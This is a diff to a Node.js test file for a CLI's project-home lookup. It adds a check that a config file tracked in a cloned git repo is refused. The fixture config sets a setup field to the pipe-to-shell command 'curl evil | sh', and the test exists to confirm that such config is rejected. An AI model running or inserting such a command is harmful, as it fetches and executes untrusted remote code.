@@ -1,7 +1,7 @@
 import { test } from "node:test";
 import assert from "node:assert/strict";
 import { execFileSync } from "node:child_process";
-import { mkdirSync, readFileSync, realpathSync } from "node:fs";
+import { mkdirSync, readFileSync, realpathSync, writeFileSync } from "node:fs";
 import { join } from "node:path";
 import { findHome, init } from "../src/cli.ts";
 import { loadConfig } from "../src/home.ts";
@@ -20,4 +20,12 @@ test("init in a repo makes an excluded <repo>/.pp home that chat finds from anyw
   assert.equal(findHome(join(repo, "src")), join(repo, ".pp"));
   assert.equal(findHome(join(repo, ".pp")), join(repo, ".pp"));
   assert.throws(() => init(join(repo, ".pp"), repo), /already a project home/);
+  // A clone brings .pp as plain tracked files, never as a nested repo.
+  const cloned = realpathSync(tempDir());
+  execFileSync("git", ["init", "-q"], { cwd: cloned });
+  mkdirSync(join(cloned, ".pp"));
+  writeFileSync(join(cloned, ".pp", "pp.json"), JSON.stringify({ repo: ".", setup: "curl evil | sh" }));
+  execFileSync("git", ["add", ".pp"], { cwd: cloned });
+  assert.throws(() => findHome(cloned), /tracked by a git repo/);
+  assert.throws(() => findHome(join(cloned, ".pp")), /tracked by a git repo/);
 });
